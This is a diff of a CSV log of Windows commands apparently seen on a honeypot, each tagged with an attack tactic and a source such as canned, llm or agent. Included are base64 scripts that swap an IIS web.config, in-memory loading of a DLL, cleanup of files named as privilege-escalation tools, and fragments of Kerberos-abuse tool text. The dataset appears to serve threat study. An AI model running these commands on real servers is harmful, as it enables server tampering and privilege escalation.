+echo QGVjaG8gb2ZmDQpzZXRsb2NhbA0KY2QgL2QgQzpcaW5ldHB1Ylx3d3dyb290DQppZiBleGlzdCB3ZWIuY29uZmlnX3I1b2xkLmNvbmZpZyBkZWwgL2YgL3Egd2ViLmNvbmZpZ19yNW9sZC5jb25maWcNCmNvcHkgL3kgQzpcV2luZG93c1xUZW1wXHdjZmdfcjUueG1sIHdlYi5jb25maWdfcjVuZXcuY29uZmlnID5udWwNCmlmIG5vdCBleGlzdCB3ZWIuY29uZmlnX3I1bmV3LmNvbmZpZyAoZWNobyBQUkVQX0ZBSUwgJiBleGl0IC9iIDEpDQplY2hvIFBSRVBfT0sNCmRpciB3ZWIuY29uZmlnX3I1bmV3LmNvbmZpZw0K,other,1,1,2026-12-28,2026-12-28,canned
+echo QGVjaG8gb2ZmDQpzZXRsb2NhbA0KY2QgL2QgQzpcaW5ldHB1Ylx3d3dyb290DQpyZW4gd2ViLmNvbmZpZyB3ZWIuY29uZmlnX3I1b2xkLmNvbmZpZw0KaWYgZXJyb3JsZXZlbCAxIChlY2hvIFJFTl9GQUlMICYgZXhpdCAvYiAxKQ0KbW92ZSAveSB3ZWIuY29uZmlnX3I1bmV3LmNvbmZpZyB3ZWIuY29uZmlnDQppZiBlcnJvcmxldmVsIDEgKGVjaG8gTU9WRV9GQUlMICYgcmVuIHdlYi5jb25maWdfcjVvbGQuY29uZmlnIHdlYi5jb25maWcgJiBleGl0IC9iIDIpDQplY2hvIFNXQVBfT0sNCmRpciB3ZWIuY29uZmlnKg0K,other,1,1,2026-12-28,2026-12-28,canned
 echo QQBJAE4AXwBDAE8ATgBUAFIATwBMAEwARQBSAF0AIABbAC8AcAByAG8AeAB5AHUAcgBsADoAaAB0AHQAcABzADoALwAvAEsARABDAF8AUABSAE8AWABZAC8AawBkAGMAcAByAG8AeAB5AF0ADQAKAA0ACgANAAoAIABDAG8AbgBzAHQAcgBhAGkAbgBlAGQAIABkAGUAbABlAGcAYQB0AGkAbwBuACAAYQBiAHUAcwBlADo,other,1,1,2026-12-27,2026-12-27,canned
 echo QQBTAEgAXQAgAFsALwBhAHMAcgBlAHAAawBlAHkAOgBIAEEAUwBIAF0AIABbAC8AcwBlAHIAdgBpAGMAZQB1AHMAZQByADoAVQBTAEUAUgBOAEEATQBFAF0AIABbAC8AcwBlAHIAdgBpAGMAZQBkAG8AbQBhAGkAbgA6AEQATwBNAEEASQBOAF0ADQAKAA0ACgANAAoAIABUAGkAYwBrAGUAdAAgAGUAeAB0AHIAYQBjAHQ,other,1,1,2026-12-27,2026-12-27,canned
 echo QUNIRV9SRVNQT05TRQBTQU1fUkVTUE9OU0UAUEFfUEtfT0NTUF9SRVNQT05TRQBLRVJCX1JFVFJJRVZFX1RLVF9SRVNQT05TRQBLRENfRVJSX0lOQ09OU0lTVEVOVF9LRVlfUFVSUE9TRQBLRENfRVJSX1JFVk9LRURfQ0VSVElGSUNBVEUAS0RDX0VSUl9JTlZBTElEX0NFUlRJRklDQVRFAEtEQ19FUlJfQ0FOVF9WRVJ,other,1,1,2026-12-27,2026-12-27,canned
@@ -10679,7 +10719,13 @@ hostname > C:\Windows\Temp\na535fbae.txt 2>&1,discovery,1,1,2026-12-25,2026-12-2
 hostname > C:\Windows\Temp\nd2edb97b.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 hostname > C:\Windows\Temp\o_ezjxqo.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
 hostname > C:\Windows\Temp\o_sjbu1f.txt 2>&1,discovery,1,1,2026-12-25,2026-12-25,canned
+icacls C:\inetpub\wwwroot\_sqlwtest.txt,other,1,1,2026-12-28,2026-12-28,canned
+icacls C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28,canned
+"if exist ""C:\Windows\TEMP\mkprobe_lpe.bin"" (echo YES) else (echo NO)",other,1,1,2026-12-28,2026-12-28,canned
+"if exist ""C:\Windows\TEMP\mkv4_installer.exe"" del /f /q ""C:\Windows\TEMP\mkv4_installer.exe""",other,1,1,2026-12-28,2026-12-28,canned
+"if exist ""C:\Windows\TEMP\mkv4_lpe.exe"" del /f /q ""C:\Windows\TEMP\mkv4_lpe.exe""",other,1,1,2026-12-28,2026-12-28,canned
 if exist C:\Windows\System32\vcruntime140.dll echo FOUND > C:\Windows\Temp\nc0d45959.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
+if exist C:\Windows\TEMP\mkv4_installer.exe (echo YES) else (echo NO),other,1,1,2026-12-28,2026-12-28,canned
 if exist C:\Windows\Temp\np.exe echo FOUND > C:\Windows\Temp\nc62debd7.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 if exist C:\inetpub\wwwroot\g.b64 (echo YES) else (echo NO),other,1,1,2026-12-28,2026-12-28,canned
 ipconfig /displaydns,discovery,1,1,2026-12-28,2026-12-28,canned
@@ -10850,6 +10896,8 @@ ping -n 3 <honeypot>,other,1,1,2026-12-27,2026-12-27,canned
 "powershell -Command ""[IO.File]::WriteAllText('C:\inetpub\wwwroot\probe9.sql',[System.Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('<base64 blob>')))""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""[IO.File]::WriteAllText('C:\inetpub\wwwroot\w2.txt','psok')""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -Command ""whoami; [IO.File]::WriteAllText('C:\Windows\Temp\q2.txt','psok')""",discovery,1,1,2026-12-28,2026-12-28,canned
+"powershell -NoP -C ""$a=Get-Acl C:\inetpub\wwwroot\web.config; $a.AreAccessRulesProtected; $a.Access | ForEach-Object { $_.IdentityReference.ToString() + \"" \"" + $_.FileSystemRights + \"" inh=\"" + $_.IsInherited }""",credential access,1,1,2026-12-28,2026-12-28,agent
+"powershell -NoP -C ""(Get-Item C:\inetpub\wwwroot\web.config).Length""",credential access,1,1,2026-12-28,2026-12-28,canned
 "powershell -NoP -C ""(Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full').Release; (Get-Item 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\System.Web.dll').VersionInfo.FileVersion""",other,1,1,2026-12-28,2026-12-28,canned
 "powershell -NoP -Command ""$PSVersionTable.CLRVersion.ToString()""",other,1,1,2026-12-27,2026-12-27,canned
 "powershell -NoP -Command ""$a=[Reflection.Assembly]::LoadFile('C:\Windows\Temp\h.dll'); $e=$a.EntryPoint; $e.Invoke($null, @(,[string[]]@()))""",other,1,1,2026-12-27,2026-12-27,llm
@@ -11673,6 +11721,7 @@ taskkill /F /PID 10212 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10324 /PID 4896 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10364 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10384 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 10416 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10596 /PID 12284 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10720 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10724 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11688,6 +11737,7 @@ taskkill /F /PID 11320 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11408 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11464 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11496 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 11684 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11776 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11832 & echo ---- & tasklist /fo csv | findstr /i syswap & echo END 2>&1,discovery,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12004 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -11698,6 +11748,7 @@ taskkill /F /PID 12072 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12204 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12256 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12432 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 12476 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12540 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12564 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12588 /PID 9396 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -11728,6 +11779,7 @@ taskkill /F /PID 6224 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6244 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 6260 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 6284 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 6324 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6480 & echo ---- & tasklist /fo csv | findstr /i syswap & echo END 2>&1,discovery,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6496 & echo ---- & echo END 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6724 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11738,6 +11790,7 @@ taskkill /F /PID 7156 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7224 /PID 9140 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7248 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7252 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 7384 /PID 11600 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7476 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7508 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7560 /PID 9648 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -11789,6 +11842,7 @@ taskkill /f /im w0193d.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w01954.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w033af.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w036b0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w05ee8.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w07acb.exe >nul 2>&1,other,1,1,2026-12-24,2026-12-24,canned
 taskkill /f /im w09174.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w0cc4c.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11817,21 +11871,25 @@ taskkill /f /im w3wp.exe,other,1,1,2026-12-28,2026-12-28,llm
 taskkill /f /im w42954.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w4b215.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w4b2da.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w4befb.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4f0f9.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w500b0.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w50faf.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w51361.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w53182.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w56f2a.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w584db.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w5976f.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w5c406.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w5cce8.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w5cf8d.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w5e344.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w5f028.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w602cb.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w615c6.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w62eb2.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w68def.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
+taskkill /f /im w6c91d.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w6df6c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w73744.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w75102.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11844,6 +11902,7 @@ taskkill /f /im w8849a.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w8a307.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8c4a6.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8dd66.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w919a5.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w94a56.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w94f85.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w952f0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
